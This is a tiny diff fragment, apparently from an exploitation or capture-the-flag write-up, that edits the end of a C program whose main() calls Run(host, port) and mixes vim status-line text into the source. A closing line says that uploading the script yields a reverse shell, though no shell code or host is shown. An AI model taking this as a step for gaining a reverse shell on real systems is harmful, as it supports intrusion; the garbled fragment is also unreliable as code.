@@ -77,8 +77,7 @@ int main(int argc, char **argv) {
         Run(host, port);
     }
     return 0;
-}
-                                                              74,2          Bot
+}                                                             74,2          Bot
 `
 
 after uploading above script you get reverse shell
